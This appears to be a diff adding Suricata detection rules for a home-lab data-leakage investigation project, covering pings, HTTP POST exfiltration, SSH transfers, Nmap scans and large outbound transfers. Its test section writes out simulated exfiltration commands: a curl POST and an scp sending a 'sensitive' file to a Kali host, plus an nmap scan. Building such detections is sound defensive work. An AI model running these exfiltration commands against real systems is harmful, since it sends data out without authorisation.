@@ -1,0 +1,77 @@
+# Suricata Custom Detection Rules — ShadowSOC Lab
+# File: /etc/suricata/rules/local.rules
+# Author: Yogesh Sharda
+# Project: ShadowSOC — Sensitive Data Leakage Investigation Lab
+#
+# USAGE:
+#   sudo nano /etc/suricata/rules/local.rules
+#   (paste rules below)
+#   sudo systemctl restart suricata
+#   sudo tail -f /var/log/suricata/fast.log
+#
+# VERIFY RULES LOADED:
+#   sudo suricata --list-keywords | grep sid
+#   or check: sudo journalctl -u suricata | grep "rules loaded"
+
+# ══════════════════════════════════════════════════════════════════════
+# RULE 1 — ICMP Ping Detection
+# Detects any ICMP traffic (reconnaissance / host discovery)
+# MITRE: T1018 — Remote System Discovery
+# ══════════════════════════════════════════════════════════════════════
+alert icmp any any -> any any (msg:"ICMP Ping Detected"; sid:1000001; rev:1;)
+
+# ══════════════════════════════════════════════════════════════════════
+# RULE 2 — HTTP POST Exfiltration Detection
+# Detects outbound HTTP POST requests (web-based data exfiltration)
+# MITRE: T1048.002 — Exfiltration Over Unencrypted HTTP
+# ══════════════════════════════════════════════════════════════════════
+alert http any any -> any any (msg:"Possible Data Exfiltration"; flow:to_server,established; content:"POST"; http_method; sid:100001; rev:1;)
+
+# ══════════════════════════════════════════════════════════════════════
+# RULE 3 — SSH Connection Detection
+# Detects all SSH connections on port 22
+# MITRE: T1048 — Exfiltration Over Alternative Protocol (SSH/SCP)
+# ══════════════════════════════════════════════════════════════════════
+alert tcp any any -> any 22 (msg:"SSH Connection Detected"; sid:1000005; rev:1;)
+
+# ══════════════════════════════════════════════════════════════════════
+# RULE 4 — SSH Exfiltration Attempt (Outbound)
+# More specific: detects outbound connections TO port 22
+# Useful for catching SCP file transfers leaving the machine
+# MITRE: T1041 — Exfiltration Over C2 Channel
+# ══════════════════════════════════════════════════════════════════════
+alert tcp any any -> any 22 (msg:"SSH Exfiltration Attempt - Outbound"; flow:to_server; sid:100002; rev:1;)
+
+# ══════════════════════════════════════════════════════════════════════
+# RULE 5 — Nmap SYN Port Scan Detection
+# Detects TCP SYN packets to multiple ports in rapid succession
+# MITRE: T1046 — Network Service Discovery
+# ══════════════════════════════════════════════════════════════════════
+alert tcp any any -> $HOME_NET any (msg:"Possible Nmap SYN Port Scan"; flags:S; threshold: type threshold, track by_src, count 20, seconds 3; sid:1000010; rev:1;)
+
+# ══════════════════════════════════════════════════════════════════════
+# RULE 6 — Large File Transfer Detection
+# Detects unusual data volume being sent outbound
+# Useful for detecting bulk exfiltration
+# ══════════════════════════════════════════════════════════════════════
+alert tcp any any -> !$HOME_NET any (msg:"Large Outbound Data Transfer Detected"; dsize:>5000; sid:1000020; rev:1;)
+
+# ══════════════════════════════════════════════════════════════════════
+# HOW TO TEST EACH RULE:
+#
+# Rule 1 (ICMP):
+#   ping 192.168.122.80
+#   → "ICMP Ping Detected" appears in fast.log
+#
+# Rule 2 (HTTP POST):
+#   curl -X POST -F "file=@company.txt" http://192.168.122.67:8080
+#   → "Possible Data Exfiltration" appears in fast.log
+#
+# Rule 3 & 4 (SSH):
+#   scp ~/sensitive_data/company.txt kali@192.168.122.67:/home/kali/
+#   → "SSH Connection Detected" appears in fast.log
+#
+# Rule 5 (Nmap):
+#   nmap -sV 192.168.122.80 (from Kali)
+#   → Multiple SYN packets trigger scan detection
+# ══════════════════════════════════════════════════════════════════════
